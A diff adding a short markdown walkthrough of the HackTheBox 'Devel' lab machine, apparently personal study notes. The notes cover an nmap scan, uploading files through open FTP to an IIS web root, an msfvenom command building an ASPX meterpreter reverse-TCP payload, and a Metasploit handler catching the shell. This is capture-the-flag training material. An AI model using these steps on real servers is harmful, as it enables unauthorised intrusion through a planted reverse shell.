@@ -1,0 +1,26 @@
+## Using Devel machine from HackTheBox
+
+- nmap -A- -T4 -p- ip
+- ![[Pasted image 20250426120547.png]]
+- we can see http and iis server hosted at port 80 means there is a website
+- we will try connecting to ftp port as ftp port is also open.
+- create a test text file 
+- ftp ip
+- give any username
+- put test.txt
+- goto wo website/test.txt if we see text file content means it has been uploaded and files are accessible via website
+- if no we can enum on directory to find where file went.
+- new tab
+- now we want aspx file for running it for penetration as the website is using asp.net and using iis server.
+- msfvenom -p windows/meterpreter/reverse_tcp LHOST=kaliip LPORT=port -f aspx > exploit.aspx
+- msfconsole
+- use exploit/multi/handler
+- set payload windows/meterpreter/reverse_tcp
+- set LHOST
+- run
+- reconnect to ftp 
+- put exploit.aspx
+- goto to the website/file
+- shell got opened
+- sysinfo
+- 
